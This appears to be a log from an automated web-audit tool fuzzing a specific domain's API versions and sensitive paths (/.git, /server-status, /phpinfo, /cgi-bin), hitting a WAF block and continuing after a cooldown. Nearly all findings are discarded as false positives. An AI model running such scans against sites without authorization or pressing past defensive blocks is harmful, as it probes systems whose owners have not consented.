+[2026-01-15T16:39:19.742Z] [OBSERVATION] [FALSE-POSITIVE] Similarity 100% to baseline. Finding discarded.
+[2026-01-15T16:39:19.742Z] [ACTION] [AGGRESSIVE-AUDIT] Fuzzing Backend: https://riyeda.tn/api/v3
+[2026-01-15T16:39:19.742Z] [ACTION] 🛡️ [PENTEST-FRAMEWORK] INITIALIZING AGGRESSIVE AUDIT: https://riyeda.tn/api/v3
+[2026-01-15T16:39:25.197Z] [OBSERVATION] [FALSE-POSITIVE] Similarity 100% to baseline. Finding discarded.
+[2026-01-15T16:39:30.691Z] [OBSERVATION] [FALSE-POSITIVE] Similarity 100% to baseline. Finding discarded.
+[2026-01-15T16:39:35.569Z] [OBSERVATION] [FALSE-POSITIVE] Similarity 100% to baseline. Finding discarded.
+[2026-01-15T16:39:40.662Z] [OBSERVATION] [FALSE-POSITIVE] Similarity 100% to baseline. Finding discarded.
+[2026-01-15T16:39:44.717Z] [ACTION] 🚨 [JS-ERROR] Object
+[2026-01-15T16:39:48.728Z] [ACTION] 🔍 [POC_VALIDATING] GET https://riyeda.tn/api/v2 (Depth: 0)
+[2026-01-15T16:39:57.627Z] [OBSERVATION] [FALSE-POSITIVE] Similarity 100% to baseline. Finding discarded.
+[2026-01-15T16:40:00.090Z] [ACTION] [AGGRESSIVE-AUDIT] Fuzzing Backend: https://riyeda.tn/api/v2
+[2026-01-15T16:40:00.090Z] [ACTION] 🛡️ [PENTEST-FRAMEWORK] INITIALIZING AGGRESSIVE AUDIT: https://riyeda.tn/api/v2
+[2026-01-15T16:40:00.170Z] [ACTION] 🛑 [STOP] Agent terminated.
+[2026-01-15T16:40:00.176Z] [WARNING] 🚨 [PAGE-CLOSE] Page was closed unexpectedly.
+[2026-01-15T16:40:08.441Z] [OBSERVATION] [FALSE-POSITIVE] Similarity 100% to baseline. Finding discarded.
+[2026-01-15T16:40:12.859Z] [OBSERVATION] [FALSE-POSITIVE] Similarity 100% to baseline. Finding discarded.
+[2026-01-15T16:40:19.653Z] [OBSERVATION] [FALSE-POSITIVE] Similarity 100% to baseline. Finding discarded.
+[2026-01-15T16:40:24.516Z] [OBSERVATION] [FALSE-POSITIVE] Similarity 100% to baseline. Finding discarded.
+[2026-01-15T16:40:28.986Z] [ACTION] 🔍 [POC_VALIDATING] GET https://riyeda.tn/api/v1 (Depth: 0)
+[2026-01-15T16:40:35.739Z] [OBSERVATION] [FALSE-POSITIVE] Similarity 100% to baseline. Finding discarded.
+[2026-01-15T16:40:35.741Z] [ACTION] [AGGRESSIVE-AUDIT] Fuzzing Backend: https://riyeda.tn/api/v1
+[2026-01-15T16:40:35.741Z] [ACTION] 🛡️ [PENTEST-FRAMEWORK] INITIALIZING AGGRESSIVE AUDIT: https://riyeda.tn/api/v1
+[2026-01-15T16:40:42.936Z] [OBSERVATION] [FALSE-POSITIVE] Similarity 100% to baseline. Finding discarded.
+[2026-01-15T16:40:47.792Z] [OBSERVATION] [FALSE-POSITIVE] Similarity 100% to baseline. Finding discarded.
+[2026-01-15T16:40:52.834Z] [OBSERVATION] [FALSE-POSITIVE] Similarity 100% to baseline. Finding discarded.
+[2026-01-15T16:40:58.525Z] [OBSERVATION] [FALSE-POSITIVE] Similarity 100% to baseline. Finding discarded.
+[2026-01-15T16:41:02.601Z] [ACTION] 🔍 [POC_VALIDATING] GET https://riyeda.tn/api (Depth: 0)
+[2026-01-15T16:41:07.648Z] [ACTION] 🔍 [POC_VALIDATING] GET https://riyeda.tn/.git (Depth: 0)
+[2026-01-15T16:41:11.358Z] [WARNING] 🛑 [WAF-BLOCK] HTTP 403 detected. Adaptive Rate Limiting: Cooldown for 5m.
+[2026-01-15T16:41:38.609Z] [ERROR] ❌ [RESILIENT-LOOP] Exception caught on https://riyeda.tn/.git: Global Path Timeout (30s). Continuing mission.
+[2026-01-15T16:41:41.726Z] [ACTION] 🔍 [POC_VALIDATING] GET https://riyeda.tn/server-status (Depth: 0)
+[2026-01-15T16:41:50.650Z] [OBSERVATION] [FALSE-POSITIVE] Similarity 100% to baseline. Finding discarded.
+[2026-01-15T16:41:50.650Z] [ACTION] [AGGRESSIVE-AUDIT] Fuzzing Backend: https://riyeda.tn/server-status
+[2026-01-15T16:41:50.650Z] [ACTION] 🛡️ [PENTEST-FRAMEWORK] INITIALIZING AGGRESSIVE AUDIT: https://riyeda.tn/server-status
+[2026-01-15T16:41:55.981Z] [OBSERVATION] [FALSE-POSITIVE] Similarity 100% to baseline. Finding discarded.
+[2026-01-15T16:42:00.344Z] [OBSERVATION] [FALSE-POSITIVE] Similarity 100% to baseline. Finding discarded.
+[2026-01-15T16:42:05.075Z] [OBSERVATION] [FALSE-POSITIVE] Similarity 100% to baseline. Finding discarded.
+[2026-01-15T16:42:10.408Z] [OBSERVATION] [FALSE-POSITIVE] Similarity 100% to baseline. Finding discarded.
+[2026-01-15T16:42:14.994Z] [ACTION] 🔍 [POC_VALIDATING] GET https://riyeda.tn/phpinfo (Depth: 0)
+[2026-01-15T16:42:23.467Z] [OBSERVATION] [FALSE-POSITIVE] Similarity 100% to baseline. Finding discarded.
+[2026-01-15T16:42:27.937Z] [ACTION] [AGGRESSIVE-AUDIT] Fuzzing Backend: https://riyeda.tn/phpinfo
+[2026-01-15T16:42:27.937Z] [ACTION] 🛡️ [PENTEST-FRAMEWORK] INITIALIZING AGGRESSIVE AUDIT: https://riyeda.tn/phpinfo
+[2026-01-15T16:42:32.721Z] [OBSERVATION] [FALSE-POSITIVE] Similarity 100% to baseline. Finding discarded.
+[2026-01-15T16:42:39.350Z] [OBSERVATION] [FALSE-POSITIVE] Similarity 100% to baseline. Finding discarded.
+[2026-01-15T16:42:44.452Z] [OBSERVATION] [FALSE-POSITIVE] Similarity 100% to baseline. Finding discarded.
+[2026-01-15T16:42:49.157Z] [OBSERVATION] [FALSE-POSITIVE] Similarity 100% to baseline. Finding discarded.
+[2026-01-15T16:42:52.840Z] [ACTION] 🔍 [POC_VALIDATING] GET https://riyeda.tn/cgi-bin (Depth: 0)
+[2026-01-15T16:43:00.729Z] [OBSERVATION] [FALSE-POSITIVE] Similarity 100% to baseline. Finding discarded.
+[2026-01-15T16:43:00.730Z] [ACTION] [AGGRESSIVE-AUDIT] Fuzzing Backend: https://riyeda.tn/cgi-bin
+[2026-01-15T16:43:00.730Z] [ACTION] 🛡️ [PENTEST-FRAMEWORK] INITIALIZING AGGRESSIVE AUDIT: https://riyeda.tn/cgi-bin
+[2026-01-15T16:43:05.432Z] [OBSERVATION] [FALSE-POSITIVE] Similarity 100% to baseline. Finding discarded.
+[2026-01-15T16:43:10.612Z] [OBSERVATION] [FALSE-POSITIVE] Similarity 100% to baseline. Finding discarded.
+[2026-01-15T16:43:14.990Z] [OBSERVATION] [FALSE-POSITIVE] Similarity 100% to baseline. Finding discarded.
+[2026-01-15T16:43:21.382Z] [OBSERVATION] [FALSE-POSITIVE] Similarity 100% to baseline. Finding discarded.
+[2026-01-15T16:43:24.734Z] [ACTION] 🔍 [POC_VALIDATING] GET https://riyeda.tn/register (Depth: 0)
+[2026-01-15T16:43:32.588Z] [OBSERVATION] [FALSE-POSITIVE] Similarity 100% to baseline. Finding discarded.
+[2026-01-15T16:43:35.512Z] [ACTION] [AGGRESSIVE-AUDIT] Fuzzing Backend: https://riyeda.tn/register
+[2026-01-15T16:43:35.512Z] [ACTION] 🛡️ [PENTEST-FRAMEWORK] INITIALIZING AGGRESSIVE AUDIT: https://riyeda.tn/register
+[2026-01-15T16:43:40.406Z] [OBSERVATION] [FALSE-POSITIVE] Similarity 100% to baseline. Finding discarded.
+[2026-01-15T16:43:46.884Z] [OBSERVATION] [FALSE-POSITIVE] Similarity 100% to baseline. Finding discarded.
+[2026-01-15T16:43:51.930Z] [OBSERVATION] [FALSE-POSITIVE] Similarity 100% to baseline. Finding discarded.
+[2026-01-15T16:43:57.842Z] [OBSERVATION] [FALSE-POSITIVE] Similarity 100% to baseline. Finding discarded.
+[2026-01-15T16:44:02.204Z] [ACTION] 🔍 [POC_VALIDATING] GET https://riyeda.tn/subscribe (Depth: 0)
+[2026-01-15T16:44:11.611Z] [OBSERVATION] [FALSE-POSITIVE] Similarity 100% to baseline. Finding discarded.
+[2026-01-15T16:44:13.814Z] [ACTION] [AGGRESSIVE-AUDIT] Fuzzing Backend: https://riyeda.tn/subscribe
+[2026-01-15T16:44:13.815Z] [ACTION] 🛡️ [PENTEST-FRAMEWORK] INITIALIZING AGGRESSIVE AUDIT: https://riyeda.tn/subscribe
+[2026-01-15T16:44:18.507Z] [OBSERVATION] [FALSE-POSITIVE] Similarity 100% to baseline. Finding discarded.
+[2026-01-15T16:44:23.747Z] [OBSERVATION] [FALSE-POSITIVE] Similarity 100% to baseline. Finding discarded.
+[2026-01-15T16:44:29.089Z] [OBSERVATION] [FALSE-POSITIVE] Similarity 100% to baseline. Finding discarded.
+[2026-01-15T16:44:33.613Z] [OBSERVATION] [FALSE-POSITIVE] Similarity 100% to baseline. Finding discarded.
+[2026-01-15T16:44:37.716Z] [SUCCESS] 🏁 [QUEUE-EMPTY] All tasks in priority queue processed.
